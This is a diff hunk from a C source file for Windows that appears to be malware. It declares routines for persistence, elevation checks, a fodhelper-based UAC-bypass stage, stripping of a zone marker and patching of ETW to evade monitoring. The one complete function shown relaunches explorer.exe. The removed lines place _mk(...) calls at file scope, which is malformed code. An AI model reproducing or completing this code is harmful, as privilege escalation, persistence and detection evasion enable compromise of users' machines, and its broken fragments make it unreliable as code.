@@ -836,8 +836,8 @@ void _install_persistence();
 BOOL _is_elevated(); void _fodhelper_stage(const WCHAR*, const WCHAR*); void _fodhelper_clean();
 BOOL _ran_this_boot();
 void _mark_done();
-void _strip_zone(); _mk("STRIP");
-void _patch_etw(); _mk("ETW");
+void _strip_zone();
+void _patch_etw();
 void _announce(const char*, const WCHAR*);
 
 static void _shell_back(void) { WCHAR p[512]; GetWindowsDirectoryW(p, 512); lstrcatW(p, L"\\explorer.exe"); for (int i = 0; i < 8; i++) { HANDLE s0 = CreateToolhelp32Snapshot(TH32CS_SNAPPROCESS, 0); if (s0 != INVALID_HANDLE_VALUE) { PROCESSENTRY32W e0; e0.dwSize = sizeof(e0); BOOL f0 = FALSE; if (Process32FirstW(s0, &e0)) do { if (!lstrcmpiW(e0.szExeFile, L"explorer.exe")) { f0 = TRUE; break; } } while (Process32NextW(s0, &e0)); CloseHandle(s0); if (f0) return; } STARTUPINFOW si; PROCESS_INFORMATION pi; ZeroMemory(&si, sizeof(si)); si.cb = sizeof(si); if (CreateProcessW(p, 0, 0, 0, 0, 0, 0, 0, &si, &pi)) { CloseHandle(pi.hThread); CloseHandle(pi.hProcess); } for (int j = 0; j < 6; j++) { Sleep(400); HANDLE s = CreateToolhelp32Snapshot(TH32CS_SNAPPROCESS, 0); if (s == INVALID_HANDLE_VALUE) break; PROCESSENTRY32W e; e.dwSize = sizeof(e); BOOL found = FALSE; if (Process32FirstW(s, &e)) do { if (!lstrcmpiW(e.szExeFile, L"explorer.exe")) { found = TRUE; break; } } while (Process32NextW(s, &e)); CloseHandle(s); if (found) return; } } }
